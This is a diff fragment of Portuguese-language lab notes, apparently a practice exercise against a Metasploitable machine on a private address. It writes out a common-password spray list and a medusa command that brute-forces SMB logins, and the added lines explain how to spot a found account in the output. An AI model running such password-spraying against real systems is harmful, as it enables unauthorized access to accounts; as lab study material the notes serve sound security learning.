@@ -119,3 +119,5 @@ echo -e "password\n123456\nWelcome123\nmsfadmin" > senhas spray.txt
 
 Realizando ataque com medusa com esse código:
 medusa -h 192.168.56.101 -U smb_users.txt -P senhas spray.txt -M smbnt -t 2 -T 50
+
+Após ele retonar as informações, todas as tentativas vão estar com a palavra 'ACOUNT CHECK' que significa que ele testou, quando aparecer a palavra 'ACOUNT FOUND' é porque ele achou o acesso e a partir daí é fazer os testes.
